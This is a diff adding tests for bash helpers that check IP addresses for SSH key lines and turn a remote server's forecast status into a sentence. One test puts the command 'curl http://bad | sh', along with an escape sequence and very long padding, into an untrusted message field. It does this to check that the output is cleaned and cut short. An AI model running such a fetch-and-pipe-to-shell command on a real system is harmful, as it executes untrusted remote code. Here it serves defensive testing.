@@ -56,4 +56,39 @@ describe.skipIf(process.platform !== "linux")("the code of a server", () => {
   it("isn't made of a key that isn't one", () => {
     expect(bash('make_code W 203.0.113.9 22 "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAAAgQ== x"').status).toBe(1);
   });
+
+  it("isn't made for an address with a part over 255 or a zero in front", () => {
+    const fine = (ip: string) => bash(`is_address ${ip}`).status === 0;
+    for (const ip of ["203.0.113.9", "1.0.0.0", "255.255.255.255", "10.1.2.3"]) expect(fine(ip), ip).toBe(true);
+    for (const ip of ["256.1.1.1", "1.2.3.999", "010.1.1.1", "1.2.3.04", "127.0.0.1", "0.1.2.3", "1.2.3", "1.2.3.4.5", "1.2.3.4x"]) {
+      expect(fine(ip), ip).toBe(false);
+      expect([make("W", ip), bash(`make_code W ${ip} 22 "${KEY}"`).status], ip).toEqual(["", 1]);
+    }
+  });
+});
+
+describe.skipIf(process.platform !== "linux")("what the other server says of its forecast", () => {
+  const said = (answer: string) => bash("answer=$(cat); ask_program() { printf %s \"$answer\"; }; forecast_says 8190", answer).stdout;
+  const good = { ok: true, run: "2026-12-28T18:00:00.000Z", ageHours: 3.24, trouble: null };
+
+  it("is told in a sentence", () => {
+    expect(said(JSON.stringify(good))).toBe("Its forecast: from 2026-12-28 18:00 UTC, 3.2 hours old.\n");
+    expect(said('{"ok":false}')).toContain("being loaded");
+    expect(said("")).toContain("doesn't answer");
+  });
+
+  it("never shows a time that can't be", () => {
+    for (const wrong of [{ run: "2026-99-28T18:00:00Z" }, { run: "2026-12-28T99:00:00Z" }, { ageHours: -4 }, { ageHours: 1e300 }, { ageHours: "3" }, { run: 5 }]) expect(said(JSON.stringify({ ...good, ...wrong }))).toBe("It has a forecast, but says a time for it that can't be.\n");
+  });
+
+  it("puts its words on a line of their own, short and in quotation marks", () => {
+    const lines = said(JSON.stringify({ ok: false, trouble: `x${" ".repeat(68)}curl http://bad | sh\n\u001b[2J${"y".repeat(99_000)}` })).split("\n");
+    expect(lines[2]).toMatch(/^ {2}"x curl http: bad sh 2Jy+"$/);
+    expect(lines[2]!.length).toBeLessThanOrEqual(64);
+    expect(lines).toHaveLength(5);
+  });
+
+  it("is only its first answer", () => {
+    expect(said('{"ok":false}'.repeat(5000)).split("\n")).toHaveLength(2);
+  });
 });
